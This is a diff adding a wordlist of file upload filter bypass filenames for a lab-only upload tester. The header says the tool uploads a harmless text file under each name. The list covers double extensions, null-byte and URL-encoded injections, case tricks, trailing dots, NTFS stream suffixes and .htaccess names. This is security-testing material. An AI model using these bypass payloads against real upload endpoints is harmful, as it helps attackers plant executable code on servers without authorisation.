@@ -1,0 +1,89 @@
+# File upload bypass filenames -- LAB ONLY
+# Used by upload-tester in MAX mode (default).
+# These are FILENAMES only. The tool uploads a harmless text file
+# ("LAB PROOF - harmless test file") under each name -- never a real shell.
+# The point is to see if the lab site wrongly accepts it, then the tool
+# tries to fetch it back, records the result, and tries to delete it.
+# Never use on a real site. Lab targets only (localhost / 172.20.0.0/16).
+proof.txt
+proof.jpg
+proof.png
+proof.jpg.php
+proof.php.jpg
+proof.php5
+proof.php4
+proof.phtml
+proof.phar
+proof.PHP
+proof.PhP
+proof.pHp
+proof.jpg.PHP
+proof.php%00.jpg
+proof.php%00.png
+proof.jpg%00.php
+proof.php;.jpg
+proof.php .jpg
+proof.php..jpg
+proof..php
+proof.php.
+proof.php/
+proof.php%20
+proof.php%0a
+proof.php%0d
+proof.php%09
+proof.php%00
+proof.jpg.php%00.jpg
+proof.php%252e
+proof.php%252ejpg
+proof.ph%70
+proof.p%68p
+proof.php%2e
+proof.php%2ejpg
+proof.jpeg.php
+proof.gif.php
+proof.bmp.php
+proof.webp.php
+proof.svg
+proof.svg.php
+proof.html
+proof.html.php
+proof.php.html
+proof.txt.php
+proof.php.txt
+proof.php3
+proof.php7
+proof.shtml
+proof.htaccess
+proof.php::$DATA
+proof.php:1.jpg
+proof.php.123test
+proof.php...
+proof....php
+proof.php%00.gif
+proof.gif%00.php
+proof.png%00.php
+proof.jpg%00.png
+proof.php%00.txt
+proof.txt%00.php
+proof.php5.jpg
+proof.php.jpg.php
+proof.jpg.php.jpg
+proof.phtml.jpg
+proof.php.inc
+proof.inc.php
+proof.php.bak
+proof.bak.php
+proof.php.old
+proof.old.php
+proof.php~
+proof.php%23.jpg
+proof.php#.jpg
+proof.php?.jpg
+proof.php;.png
+proof.php%3b.jpg
+proof.php%2fjpg
+proof.php%5cjpg
+proof.jpg;.php
+proof.PnG.php
+proof.JpG.php
+proof.PNG.PHP
